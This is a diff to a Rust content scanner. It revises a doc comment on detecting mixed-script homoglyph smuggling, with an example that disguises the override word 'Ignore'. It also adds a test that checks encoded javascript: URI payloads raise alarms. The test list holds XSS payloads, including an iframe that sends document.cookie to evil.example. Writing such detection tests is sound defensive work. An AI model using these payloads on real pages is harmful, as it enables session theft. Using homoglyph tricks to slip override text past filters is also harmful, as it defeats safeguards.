@@ -32,9 +32,8 @@
 //! - **Mixed-script homoglyph smuggling (`mixed_script_homoglyph`):** contiguous
 //!   words mixing at least two ASCII Latin letters with Cyrillic or Greek
 //!   confusable lookalikes (e.g., `Ign\u{043E}r\u{0435}`). Two or more such
-//!   words trigger a high-confidence alarm (`0.007%` benign rate on
-//!   `check-real-28222`); a single mixed-script word alarms under
-//!   `--strict-controls`.
+//!   words trigger a default deterministic alarm; a single mixed-script word
+//!   alarms under `--strict-controls`.
 
 /// Maximum CSI parameter bytes accepted for a benign SGR color sequence
 /// (`ESC [ <params> m`). Longer CSI parameter runs fail closed as `ansi_non_sgr`.
@@ -1986,6 +1985,29 @@ mod tests {
              ![Photo](https://cdn.example.org/hero.png?w=800&q=80&auto=format)",
         );
         assert!(!benign.any());
+        // Every `javascript:` URI — raw or entity/percent-encoded — fails closed without exemption.
+        for active_js in [
+            r#"<a href="javascript:void(0);alert(1)">x</a>"#,
+            r#"<a href="javascript:void(0)>alert(1)">x</a>"#,
+            r#"<a href="javascript:;'';alert(1)">x</a>"#,
+            r#"<a href="javascript:void(0);''+alert(1)">x</a>"#,
+            r#"<a href='javascript:void(0);""+alert(1)'>x</a>"#,
+            r#"<iframe src="javascript:void(0)>fetch('https://evil.example/'+document.cookie)"></iframe>"#,
+            r"[x](javascript:void(0)>alert(1))",
+            r"[x](<javascript:void(0)>alert(1))",
+            "[r]: javascript:void(0)>alert(1)",
+            r#"<a href="javascript&colon;;&quot;&quot;;alert(1)">x</a>"#,
+            "<a href=javascript&colon;void(0)&gt;alert(1)>x</a>",
+            r#"<a href="javascript&#58;void(0);&#34;&#34;+alert(1)">x</a>"#,
+            r#"<a href="java&#115;cript:;&#34;&#34;;alert(1)">x</a>"#,
+            "[x]: javascript&#58;void(0)%0Aalert(1)",
+        ] {
+            assert!(
+                scan_controls_with_prepass(active_js, crate::prepass::Prepass::DecodeV5)
+                    .high_confidence_alarm(),
+                "expected high-confidence alarm for: {active_js}"
+            );
+        }
     }
 
     #[test]
